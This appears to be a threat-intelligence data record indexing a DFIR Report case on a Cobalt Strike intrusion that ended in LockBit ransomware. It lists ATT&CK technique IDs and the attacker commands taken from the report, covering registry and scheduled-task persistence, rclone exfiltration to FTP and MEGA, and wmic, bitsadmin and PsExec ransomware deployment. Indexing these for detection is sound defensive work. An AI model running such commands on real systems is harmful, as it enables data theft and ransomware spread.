@@ -1,0 +1,169 @@
+{
+ "id": "2025-01-27-dfir-report-cobalt-strike-and-a-pair-of-socks-lead-to-lockbit-ransomware",
+ "source": "dfir-report",
+ "sourceName": "The DFIR Report",
+ "title": "Cobalt Strike and a Pair of SOCKS Lead to LockBit Ransomware",
+ "url": "https://thedfirreport.com/2025/01/27/cobalt-strike-and-a-pair-of-socks-lead-to-lockbit-ransomware/",
+ "published": "2025-01-27",
+ "summary": "Key Takeaways Case Summary This intrusion began near the end of January 2024 when the user downloaded and executed a file using the same name (setup_wm.exe) and executable icon, as the legitimate Microsoft Windows Media Configuration Utility. This executable was a Cobalt Strike beacon and, once executed, an outbound connection was established. Approximately 30 minutes […]",
+ "techniques": [
+  "T1552.001",
+  "T1486",
+  "T1562.001",
+  "T1087.002",
+  "T1069.002",
+  "T1482",
+  "T1048",
+  "T1567.002",
+  "T1615",
+  "T1003.001",
+  "T1204.002",
+  "T1036",
+  "T1036.005",
+  "T1003.003",
+  "T1059.001",
+  "T1057",
+  "T1055",
+  "T1090",
+  "T1547.001",
+  "T1021.001",
+  "T1018",
+  "T1053.005",
+  "T1569.002",
+  "T1021.002",
+  "T1071.001",
+  "T1059.003",
+  "T1047",
+  "T1028"
+ ],
+ "cves": [],
+ "queries": [],
+ "artifacts": [
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "powershell -WindowStyle hidden -Command \"if (-Not (Test-Path 'HKCU:\\\\Software\\\\Microsoft\\\\Windows\\\\CurrentVersion\\\\Run\\\\App')) { Set-ItemProperty -Path 'HKCU:\\\\Software\\\\Microsoft\\\\Windows\\\\CurrentVersion\\\\Run' -Name 'App' -Value '%PUBLIC%\\\\Music\\\\svchosts.exe' }\"",
+   "program": "powershell.exe",
+   "section": "Persistence"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "schtasks /create /ru SYSTEM /sc ONSTART /tn Update2 /tr \"cmd /c rundll32 %PUBLIC%\\music\\svcmc.dll, MainFunc\" schtasks /run /TN Update2",
+   "program": "schtasks.exe",
+   "section": "Privilege Escalation"
+  },
+  {
+   "kind": "pipe",
+   "platform": "windows",
+   "raw": "\\\\.\\pipe\\fullduplex_84",
+   "section": "Lateral Movement"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "\"%PUBLIC%\\Music\\rclone.exe\" copy E:\\REDACTED\\customers ftp1:REDACTED/customers -q --ignore-existing --REDACTED-confirm --multi-thread-streams 12 --transfers 12 --no-console",
+   "program": "rclone.exe",
+   "section": "Exfiltration"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "%WINDIR%\\system32\\cmd.exe /C .\\rclone.exe copy \"E:\\REDACTED\\domain\" mega:REDACTED/domain -q --ignore-existing --REDACTED-confirm --multi-thread-streams 12 --transfers 12 --no-console",
+   "program": "cmd.exe",
+   "section": "Exfiltration"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "\"%WINDIR%\\System32\\cmd.exe\" /C \"%PUBLIC%\\Music\\SETUP.bat\"",
+   "program": "cmd.exe",
+   "section": "Impact"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net session",
+   "program": "net.exe",
+   "section": "Impact"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net share share$=%PUBLIC%\\Music /GRANT:Everyone,READ /Y",
+   "program": "net.exe",
+   "section": "Impact"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "%WINDIR%\\system32\\cmd.exe /c \"\"%PUBLIC%\\Music\\WMI.bat\" %PUBLIC%\\Music\\SETUP.bat %PUBLIC%\\Music\\COPY.bat %PUBLIC%\\Music\\DEF.bat %PUBLIC%\\Music\\ds.exe\"",
+   "program": "cmd.exe",
+   "section": "Impact"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "wmic /node:ipv4address,REDACTED,REDACTED,REDACTED,REDACTED /user:\"domain.local\\Administrator\" /password:\"REDACTED\" process call create \"cmd.exe /c bitsadmin /transfer update_service \\\\REDACTED\\share$\\ds.exe %APPDATA%\\ds.exe&%APPDATA%\\ds.exe -pass REDACTED\"",
+   "program": "wmic.exe",
+   "section": "Impact"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "PsExec.exe /accepteula @comps1.txt -u \"domain.local\\Administrator\" -p \"REDACTED\" cmd /c COPY \"\\\\REDACTED\\share$\\ds.exe\" \"%WINDIR%\\temp\"",
+   "program": "psexec.exe",
+   "section": "Impact"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "%WINDIR%\\system32\\cmd.exe /c \"\"%PUBLIC%\\Music\\share$\\COPY.bat\"",
+   "program": "cmd.exe",
+   "truncated": true,
+   "section": "Impact"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "PsExec.exe /accepteula -d \\\\REDACTED -u \"domain.local\\Administrator\" -p \"REDACTED\"",
+   "program": "psexec.exe",
+   "section": "Impact"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "\"cmd\" /c COPY /Y \"\\\\REDACTED\\share$\\ds.exe\" \"%PUBLIC%\\Music\"",
+   "program": "cmd.exe",
+   "section": "Impact"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "%WINDIR%\\system32\\cmd.exe /c \"\"C:\\share$\\EXE1.bat\" \"",
+   "program": "cmd.exe",
+   "section": "Impact"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "C:\\share$\\PsExec.exe -d @C:\\share$\\comps1.txt -u \"domain.local\\Administrator\" -p \"REDACTED\" cmd /c %WINDIR%\\temp\\ds.exe -pass REDACTED",
+   "program": "psexec.exe",
+   "section": "Impact"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "%WINDIR%\\system32\\cmd.exe /c \"\"C:\\share$\\WMI1.bat\" \"",
+   "program": "cmd.exe",
+   "section": "Impact"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "wmic /node:@C:\\share$\\comps1.txt /user:\"domain.local\\Administrator\" /password:\"REDACTED\" process call create \"cmd.exe /c bitsadmin /transfer ds \\\\REDACTED\\share$\\ds.exe %APPDATA%\\ds.exe&%APPDATA%\\ds.exe -pass REDACTED\"",
+   "program": "wmic.exe",
+   "section": "Impact"
+  }
+ ]
+}
